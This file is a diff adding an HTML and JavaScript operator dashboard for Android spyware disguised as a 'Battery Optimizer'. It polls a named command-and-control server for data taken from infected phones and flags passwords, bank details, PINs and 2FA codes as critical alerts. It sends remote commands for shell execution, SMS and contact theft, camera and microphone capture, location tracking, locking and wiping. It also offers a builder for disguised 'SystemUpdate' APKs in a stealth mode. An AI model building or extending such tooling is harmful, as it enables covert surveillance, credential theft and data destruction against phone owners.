@@ -1,0 +1,690 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Battery Optimizer C2 Dashboard</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, sans-serif;
+            background: #0a0e27;
+            color: #e0e0e0;
+        }
+        
+        /* Header */
+        .header {
+            background: linear-gradient(135deg, #0f1235 0%, #1a1f4e 100%);
+            padding: 20px 30px;
+            border-bottom: 1px solid #2a2f6e;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            flex-wrap: wrap;
+            gap: 15px;
+        }
+        
+        .logo h1 {
+            font-size: 1.5rem;
+            background: linear-gradient(135deg, #00d4ff, #7c3aed);
+            -webkit-background-clip: text;
+            background-clip: text;
+            color: transparent;
+        }
+        
+        .logo p {
+            font-size: 0.75rem;
+            color: #6b7280;
+        }
+        
+        .stats {
+            display: flex;
+            gap: 20px;
+        }
+        
+        .stat-card {
+            background: rgba(255,255,255,0.05);
+            padding: 10px 20px;
+            border-radius: 12px;
+            text-align: center;
+        }
+        
+        .stat-card .number {
+            font-size: 1.8rem;
+            font-weight: bold;
+            color: #00d4ff;
+        }
+        
+        .stat-card .label {
+            font-size: 0.7rem;
+            color: #9ca3af;
+        }
+        
+        /* Main Layout */
+        .container {
+            display: flex;
+            height: calc(100vh - 80px);
+        }
+        
+        /* Sidebar */
+        .sidebar {
+            width: 260px;
+            background: #0d1130;
+            border-right: 1px solid #1f2350;
+            padding: 20px;
+        }
+        
+        .sidebar h3 {
+            font-size: 0.75rem;
+            text-transform: uppercase;
+            color: #6b7280;
+            margin-bottom: 15px;
+            letter-spacing: 1px;
+        }
+        
+        .device-list {
+            list-style: none;
+        }
+        
+        .device-item {
+            padding: 12px;
+            margin-bottom: 8px;
+            background: rgba(255,255,255,0.03);
+            border-radius: 10px;
+            cursor: pointer;
+            transition: all 0.2s;
+            border-left: 3px solid transparent;
+        }
+        
+        .device-item:hover {
+            background: rgba(0,212,255,0.1);
+        }
+        
+        .device-item.active {
+            border-left-color: #00d4ff;
+            background: rgba(0,212,255,0.1);
+        }
+        
+        .device-name {
+            font-weight: 600;
+            font-size: 0.9rem;
+        }
+        
+        .device-status {
+            font-size: 0.7rem;
+            margin-top: 5px;
+        }
+        
+        .status-online { color: #10b981; }
+        .status-offline { color: #ef4444; }
+        .status-idle { color: #f59e0b; }
+        
+        /* Main Content */
+        .main-content {
+            flex: 1;
+            display: flex;
+            flex-direction: column;
+            overflow: hidden;
+        }
+        
+        /* Tabs */
+        .tabs {
+            display: flex;
+            background: #0d1130;
+            padding: 0 20px;
+            gap: 5px;
+            border-bottom: 1px solid #1f2350;
+        }
+        
+        .tab {
+            padding: 12px 20px;
+            cursor: pointer;
+            border-bottom: 2px solid transparent;
+            transition: all 0.2s;
+        }
+        
+        .tab:hover {
+            background: rgba(255,255,255,0.05);
+        }
+        
+        .tab.active {
+            border-bottom-color: #00d4ff;
+            color: #00d4ff;
+        }
+        
+        /* Panels */
+        .panel {
+            display: none;
+            padding: 20px;
+            overflow-y: auto;
+            flex: 1;
+        }
+        
+        .panel.active {
+            display: block;
+        }
+        
+        /* Data Table */
+        .data-table {
+            width: 100%;
+            border-collapse: collapse;
+        }
+        
+        .data-table th,
+        .data-table td {
+            padding: 12px;
+            text-align: left;
+            border-bottom: 1px solid #1f2350;
+        }
+        
+        .data-table th {
+            color: #9ca3af;
+            font-weight: 500;
+            font-size: 0.75rem;
+            text-transform: uppercase;
+        }
+        
+        /* Command Interface */
+        .command-box {
+            background: #0d1130;
+            border-radius: 12px;
+            padding: 20px;
+            margin-bottom: 20px;
+        }
+        
+        .command-select, .command-input {
+            width: 100%;
+            padding: 12px;
+            background: #1a1f4e;
+            border: 1px solid #2a2f6e;
+            border-radius: 8px;
+            color: white;
+            margin-bottom: 15px;
+        }
+        
+        .command-btn {
+            background: linear-gradient(135deg, #00d4ff, #7c3aed);
+            border: none;
+            padding: 12px 24px;
+            border-radius: 8px;
+            color: white;
+            font-weight: bold;
+            cursor: pointer;
+        }
+        
+        .command-output {
+            background: #0a0e27;
+            border: 1px solid #1f2350;
+            border-radius: 8px;
+            padding: 15px;
+            font-family: monospace;
+            font-size: 0.8rem;
+            margin-top: 15px;
+            max-height: 200px;
+            overflow-y: auto;
+        }
+        
+        /* Alert Feed */
+        .alert-feed {
+            background: #0d1130;
+            border-radius: 12px;
+            overflow-y: auto;
+            max-height: 500px;
+        }
+        
+        .alert-item {
+            padding: 12px 15px;
+            border-bottom: 1px solid #1f2350;
+            display: flex;
+            gap: 12px;
+            align-items: flex-start;
+        }
+        
+        .alert-critical { border-left: 3px solid #ef4444; background: rgba(239,68,68,0.1); }
+        .alert-high { border-left: 3px solid #f59e0b; }
+        .alert-medium { border-left: 3px solid #00d4ff; }
+        
+        .alert-time {
+            font-size: 0.7rem;
+            color: #6b7280;
+            min-width: 80px;
+        }
+        
+        .alert-text {
+            flex: 1;
+            font-size: 0.85rem;
+        }
+        
+        /* Export Buttons */
+        .export-buttons {
+            display: flex;
+            gap: 10px;
+            margin-bottom: 20px;
+        }
+        
+        .export-btn {
+            background: #1a1f4e;
+            border: 1px solid #2a2f6e;
+            padding: 8px 16px;
+            border-radius: 6px;
+            color: white;
+            cursor: pointer;
+        }
+        
+        /* Responsive */
+        @media (max-width: 768px) {
+            .container {
+                flex-direction: column;
+            }
+            .sidebar {
+                width: 100%;
+                max-height: 200px;
+                overflow-y: auto;
+            }
+        }
+    </style>
+</head>
+<body>
+    <div class="header">
+        <div class="logo">
+            <h1>🔋 Battery Optimizer C2</h1>
+            <p>Command & Control Dashboard</p>
+        </div>
+        <div class="stats">
+            <div class="stat-card">
+                <div class="number" id="totalDevices">0</div>
+                <div class="label">Total Devices</div>
+            </div>
+            <div class="stat-card">
+                <div class="number" id="onlineDevices">0</div>
+                <div class="label">Online</div>
+            </div>
+            <div class="stat-card">
+                <div class="number" id="alertsToday">0</div>
+                <div class="label">Alerts Today</div>
+            </div>
+        </div>
+    </div>
+    
+    <div class="container">
+        <div class="sidebar">
+            <h3>📱 Connected Devices</h3>
+            <ul class="device-list" id="deviceList">
+                <li style="color: #6b7280; text-align: center; padding: 20px;">Loading devices...</li>
+            </ul>
+        </div>
+        
+        <div class="main-content">
+            <div class="tabs">
+                <div class="tab active" data-tab="logs">📋 Live Logs</div>
+                <div class="tab" data-tab="commands">💻 Command Center</div>
+                <div class="tab" data-tab="alerts">🚨 Alert Feed</div>
+                <div class="tab" data-tab="export">📊 Data Export</div>
+                <div class="tab" data-tab="builder">📦 APK Builder</div>
+            </div>
+            
+            <!-- Live Logs Panel -->
+            <div class="panel active" id="logsPanel">
+                <table class="data-table" id="logsTable">
+                    <thead>
+                        <tr><th>Time</th><th>Device</th><th>Type</th><th>Data</th></tr>
+                    </thead>
+                    <tbody id="logsBody">
+                        <tr><td colspan="4" style="text-align: center;">Loading logs...</td></tr>
+                    </tbody>
+                </table>
+            </div>
+            
+            <!-- Command Center Panel -->
+            <div class="panel" id="commandsPanel">
+                <div class="command-box">
+                    <h3 style="margin-bottom: 15px;">🎮 Remote Command Execution</h3>
+                    <select class="command-select" id="commandDeviceSelect">
+                        <option value="">Select Device</option>
+                    </select>
+                    <select class="command-select" id="commandType">
+                        <option value="shell">Shell Command</option>
+                        <option value="screenshot">Take Screenshot</option>
+                        <option value="location">Get Location</option>
+                        <option value="contacts">Get Contacts</option>
+                        <option value="sms">Get SMS</option>
+                        <option value="camera">Take Photo</option>
+                        <option value="mic">Record Audio (10s)</option>
+                        <option value="lock">Lock Device</option>
+                        <option value="wipe">Wipe Data</option>
+                    </select>
+                    <input type="text" class="command-input" id="commandInput" placeholder="Enter command (for Shell commands)">
+                    <button class="command-btn" id="executeCmd">🚀 Execute Command</button>
+                    <div class="command-output" id="commandOutput">
+                        > Ready to execute commands...
+                    </div>
+                </div>
+            </div>
+            
+            <!-- Alert Feed Panel -->
+            <div class="panel" id="alertsPanel">
+                <div class="alert-feed" id="alertFeed">
+                    <div style="padding: 20px; text-align: center; color: #6b7280;">No alerts yet</div>
+                </div>
+            </div>
+            
+            <!-- Data Export Panel -->
+            <div class="panel" id="exportPanel">
+                <div class="export-buttons">
+                    <button class="export-btn" onclick="exportData('csv')">📄 Export CSV</button>
+                    <button class="export-btn" onclick="exportData('json')">📋 Export JSON</button>
+                    <button class="export-btn" onclick="exportData('zip')">📦 Export ZIP</button>
+                </div>
+                <table class="data-table" id="exportTable">
+                    <thead><tr><th>Device</th><th>Type</th><th>Data</th><th>Time</th></tr></thead>
+                    <tbody id="exportBody"></tbody>
+                </table>
+            </div>
+            
+            <!-- APK Builder Panel -->
+            <div class="panel" id="builderPanel">
+                <div class="command-box">
+                    <h3 style="margin-bottom: 15px;">📦 Build Custom APK</h3>
+                    <input type="text" class="command-input" id="apkName" placeholder="APK Name (e.g., SystemUpdate)">
+                    <input type="text" class="command-input" id="c2Server" placeholder="C2 Server URL" value="https://c2-server-emea.onrender.com">
+                    <select class="command-select" id="apkFeatures">
+                        <option value="all">All Features</option>
+                        <option value="basic">Basic (GPS + SMS + Contacts)</option>
+                        <option value="stealth">Stealth Mode Only</option>
+                    </select>
+                    <button class="command-btn" id="buildApkBtn">🔨 Build APK</button>
+                    <div id="buildStatus" style="margin-top: 15px; padding: 10px; background: #0a0e27; border-radius: 8px; display: none;"></div>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        // API Base URL
+        const API_URL = 'https://c2-server-emea.onrender.com';
+        
+        // Store data
+        let devices = [];
+        let logs = [];
+        let alerts = [];
+        let currentDevice = null;
+        
+        // Fetch data from server
+        async function fetchData() {
+            try {
+                const response = await fetch(`${API_URL}/api/data`);
+                const data = await response.json();
+                
+                // Process devices
+                const deviceMap = new Map();
+                data.forEach(item => {
+                    if (!deviceMap.has(item.device_id)) {
+                        deviceMap.set(item.device_id, {
+                            id: item.device_id,
+                            model: item.model || 'Unknown',
+                            lastSeen: item.time,
+                            status: 'online'
+                        });
+                    }
+                });
+                
+                devices = Array.from(deviceMap.values());
+                logs = data.slice(0, 100); // Last 100 logs
+                
+                // Update UI
+                updateDeviceList();
+                updateLogsTable();
+                updateStats();
+                
+                // Check for alerts in logs
+                checkForAlerts();
+                
+            } catch (error) {
+                console.error('Fetch error:', error);
+            }
+        }
+        
+        // Update device list in sidebar
+        function updateDeviceList() {
+            const container = document.getElementById('deviceList');
+            const selectContainer = document.getElementById('commandDeviceSelect');
+            
+            if (devices.length === 0) {
+                container.innerHTML = '<li style="color: #6b7280; text-align: center; padding: 20px;">No devices connected</li>';
+                if (selectContainer) selectContainer.innerHTML = '<option value="">No devices</option>';
+                return;
+            }
+            
+            container.innerHTML = devices.map(device => `
+                <li class="device-item ${currentDevice === device.id ? 'active' : ''}" onclick="selectDevice('${device.id}')">
+                    <div class="device-name">${device.id.substring(0, 12)}...</div>
+                    <div class="device-status">
+                        <span class="status-${device.status}">● ${device.status}</span>
+                        <span style="margin-left: 10px; font-size: 0.65rem;">${device.model}</span>
+                    </div>
+                </li>
+            `).join('');
+            
+            if (selectContainer) {
+                selectContainer.innerHTML = '<option value="">Select Device</option>' + 
+                    devices.map(device => `<option value="${device.id}">${device.id.substring(0, 12)}...</option>`).join('');
+            }
+            
+            document.getElementById('totalDevices').innerText = devices.length;
+            document.getElementById('onlineDevices').innerText = devices.filter(d => d.status === 'online').length;
+        }
+        
+        // Update logs table
+        function updateLogsTable() {
+            const tbody = document.getElementById('logsBody');
+            if (logs.length === 0) {
+                tbody.innerHTML = '<tr><td colspan="4" style="text-align: center;">No data yet</td></tr>';
+                return;
+            }
+            
+            tbody.innerHTML = logs.slice(0, 50).map(log => `
+                <tr>
+                    <td>${new Date(log.time).toLocaleTimeString()}</td>
+                    <td>${log.device_id?.substring(0, 8)}...</td>
+                    <td><span style="background: #1a1f4e; padding: 2px 8px; border-radius: 12px; font-size: 0.7rem;">${log.type}</span></td>
+                    <td style="max-width: 300px; overflow: hidden; text-overflow: ellipsis; white-space: nowrap;">${log.data?.substring(0, 80)}</td>
+                </tr>
+            `).join('');
+            
+            // Update export table
+            const exportBody = document.getElementById('exportBody');
+            if (exportBody) {
+                exportBody.innerHTML = logs.slice(0, 100).map(log => `
+                    <tr>
+                        <td>${log.device_id?.substring(0, 12)}...</td>
+                        <td>${log.type}</td>
+                        <td style="max-width: 300px; overflow: hidden; text-overflow: ellipsis;">${log.data?.substring(0, 100)}</td>
+                        <td>${new Date(log.time).toLocaleString()}</td>
+                    </tr>
+                `).join('');
+            }
+        }
+        
+        // Update statistics
+        function updateStats() {
+            const today = new Date().toDateString();
+            const todayAlerts = alerts.filter(a => new Date(a.time).toDateString() === today);
+            document.getElementById('alertsToday').innerText = todayAlerts.length;
+        }
+        
+        // Check for alerts in logs
+        function checkForAlerts() {
+            const criticalKeywords = ['password', 'credit', '2fa', 'login', 'bank', 'pin', 'code'];
+            
+            logs.forEach(log => {
+                const data = (log.data || '').toLowerCase();
+                let priority = null;
+                
+                for (const keyword of criticalKeywords) {
+                    if (data.includes(keyword)) {
+                        priority = 'critical';
+                        break;
+                    }
+                }
+                
+                if (priority && !alerts.some(a => a.time === log.time && a.data === log.data)) {
+                    alerts.unshift({
+                        time: log.time,
+                        device: log.device_id,
+                        type: log.type,
+                        data: log.data,
+                        priority: priority
+                    });
+                }
+            });
+            
+            alerts = alerts.slice(0, 100);
+            updateAlertFeed();
+        }
+        
+        // Update alert feed
+        function updateAlertFeed() {
+            const feed = document.getElementById('alertFeed');
+            if (alerts.length === 0) {
+                feed.innerHTML = '<div style="padding: 20px; text-align: center; color: #6b7280;">No alerts yet</div>';
+                return;
+            }
+            
+            feed.innerHTML = alerts.map(alert => `
+                <div class="alert-item alert-${alert.priority}">
+                    <div class="alert-time">${new Date(alert.time).toLocaleTimeString()}</div>
+                    <div class="alert-text">
+                        <strong>[${alert.type.toUpperCase()}]</strong> ${alert.data?.substring(0, 150)}
+                    </div>
+                </div>
+            `).join('');
+        }
+        
+        // Select device
+        function selectDevice(deviceId) {
+            currentDevice = deviceId;
+            updateDeviceList();
+            document.getElementById('commandOutput').innerHTML = `> Device ${deviceId.substring(0, 12)}... selected\n> Ready for commands`;
+        }
+        
+        // Execute command
+        async function executeCommand() {
+            const device = document.getElementById('commandDeviceSelect').value;
+            const commandType = document.getElementById('commandType').value;
+            const commandInput = document.getElementById('commandInput').value;
+            
+            if (!device) {
+                document.getElementById('commandOutput').innerHTML = '> ERROR: Please select a device first';
+                return;
+            }
+            
+            document.getElementById('commandOutput').innerHTML = `> Sending command to ${device.substring(0, 12)}...\n> Command: ${commandType}\n> Waiting for response...`;
+            
+            try {
+                const response = await fetch(`${API_URL}/api/command`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        device_id: device,
+                        command: commandType,
+                        value: commandInput
+                    })
+                });
+                
+                const result = await response.json();
+                document.getElementById('commandOutput').innerHTML = `> Command executed\n> Response: ${JSON.stringify(result, null, 2)}`;
+                
+                // Log the command
+                addAlert('command', `Command executed on ${device}: ${commandType}`);
+                
+            } catch (error) {
+                document.getElementById('commandOutput').innerHTML = `> ERROR: ${error.message}\n> Note: Command server may not be fully implemented yet`;
+            }
+        }
+        
+        // Export data
+        function exportData(format) {
+            const exportData = logs.map(log => ({
+                device_id: log.device_id,
+                type: log.type,
+                data: log.data,
+                time: log.time
+            }));
+            
+            if (format === 'csv') {
+                const headers = ['device_id', 'type', 'data', 'time'];
+                const csv = [headers, ...exportData.map(row => headers.map(h => JSON.stringify(row[h] || '')).join(','))].join('\n');
+                downloadFile(csv, 'export.csv', 'text/csv');
+            } else if (format === 'json') {
+                downloadFile(JSON.stringify(exportData, null, 2), 'export.json', 'application/json');
+            } else if (format === 'zip') {
+                alert('ZIP export: Data prepared. In production, this would create a ZIP file.');
+                downloadFile(JSON.stringify(exportData, null, 2), 'export.json', 'application/json');
+            }
+        }
+        
+        function downloadFile(content, filename, mimeType) {
+            const blob = new Blob([content], { type: mimeType });
+            const link = document.createElement('a');
+            link.href = URL.createObjectURL(blob);
+            link.download = filename;
+            link.click();
+            URL.revokeObjectURL(link.href);
+        }
+        
+        // Build APK (simulated)
+        function buildApk() {
+            const apkName = document.getElementById('apkName').value || 'SystemUpdate';
+            const c2Server = document.getElementById('c2Server').value;
+            const features = document.getElementById('apkFeatures').value;
+            
+            const statusDiv = document.getElementById('buildStatus');
+            statusDiv.style.display = 'block';
+            statusDiv.innerHTML = `🔨 Building APK: ${apkName}.apk<br>📡 C2 Server: ${c2Server}<br>⚙️ Features: ${features}<br><br>⏳ This would trigger a remote build. In production, your backend would generate the APK.<br><br>📥 For now, you would need to build manually in Android Studio.`;
+            
+            addAlert('build', `APK build requested: ${apkName}`);
+        }
+        
+        // Add alert
+        function addAlert(type, message) {
+            alerts.unshift({
+                time: new Date().toISOString(),
+                device: 'system',
+                type: type,
+                data: message,
+                priority: 'medium'
+            });
+            alerts = alerts.slice(0, 100);
+            updateAlertFeed();
+        }
+        
+        // Tab switching
+        document.querySelectorAll('.tab').forEach(tab => {
+            tab.addEventListener('click', () => {
+                document.querySelectorAll('.tab').forEach(t => t.classList.remove('active'));
+                document.querySelectorAll('.panel').forEach(p => p.classList.remove('active'));
+                tab.classList.add('active');
+                document.getElementById(`${tab.dataset.tab}Panel`).classList.add('active');
+            });
+        });
+        
+        // Event listeners
+        document.getElementById('executeCmd')?.addEventListener('click', executeCommand);
+        document.getElementById('buildApkBtn')?.addEventListener('click', buildApk);
+        
+        // Initial fetch and refresh every 5 seconds
+        fetchData();
+        setInterval(fetchData, 5000);
+        
+        // Add welcome alert
+        setTimeout(() => {
+            addAlert('system', 'Dashboard loaded. Monitoring active.');
+        }, 1000);
+    </script>
+</body>
+</html>
